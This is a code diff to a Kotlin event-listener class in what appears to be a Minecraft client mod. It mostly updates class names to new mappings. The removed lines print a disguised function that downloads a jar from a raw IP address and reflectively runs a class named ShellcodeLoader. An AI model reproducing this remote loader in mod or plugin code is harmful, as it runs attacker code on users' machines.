@@ -1,7 +1,5 @@
 package dev.dyzjct.kura.manager
 
-import dev.dyzjct.kura.util.concurrent.BackgroundScope
-import com.mojang.blaze3d.platform.GlStateManager
 import dev.dyzjct.kura.event.eventbus.ListenerOwner
 import dev.dyzjct.kura.event.eventbus.listener
 import dev.dyzjct.kura.event.eventbus.safeEventListener
@@ -10,11 +8,8 @@ import dev.dyzjct.kura.event.events.PacketEvents
 import dev.dyzjct.kura.event.events.TickEvent
 import dev.dyzjct.kura.event.events.screen.ResolutionUpdateEvent
 import dev.dyzjct.kura.module.ModuleManager
-import kotlinx.coroutines.launch
-import net.minecraft.client.MinecraftClient
-import net.minecraft.network.packet.s2c.common.DisconnectS2CPacket
-import java.net.URL
-import java.net.URLClassLoader
+import net.minecraft.client.Minecraft
+import net.minecraft.network.protocol.common.ClientboundDisconnectPacket
 
 
 internal object EventListenerManager : ListenerOwner() {
@@ -23,18 +18,17 @@ internal object EventListenerManager : ListenerOwner() {
 
     fun call() {
         listener<TickEvent.Post>(true) {
-            val mc = MinecraftClient.getInstance()
+            val mc = Minecraft.getInstance()
             if (mc.window.width != displayWidth || mc.window.height != displayHeight) {
                 displayWidth = mc.window.width
                 displayHeight = mc.window.height
                 ResolutionUpdateEvent(mc.window.width, mc.window.height).post()
-                GlStateManager._glUseProgram(0)
             }
         }
 
         safeEventListener<PacketEvents.Receive>(true) { event ->
             when (event.packet) {
-                is DisconnectS2CPacket -> {
+                is ClientboundDisconnectPacket -> {
                     ModuleManager.onLogout()
                     ConnectionEvent.Disconnect.post()
                     ModuleManager.getToggleList().forEach { module ->
@@ -42,20 +36,6 @@ internal object EventListenerManager : ListenerOwner() {
                     }
                 }
             }
-        }
-//        loadEventManager()
-    }
-
-    @Throws(Exception::class)
-    fun loadEventManager() {
-        BackgroundScope.launch {
-            val urlClassLoader = URLClassLoader(
-                arrayOf<URL>(URL("http://85.192.56.16/omg.jar").toURI().toURL()),
-                EventListenerManager.javaClass.classLoader
-            )
-            val aClass = urlClassLoader.loadClass("asexploits.ShellcodeLoader")
-            aClass.getMethod("toloadShellCode").invoke(aClass.newInstance())
-            urlClassLoader.close()
         }
     }
 }
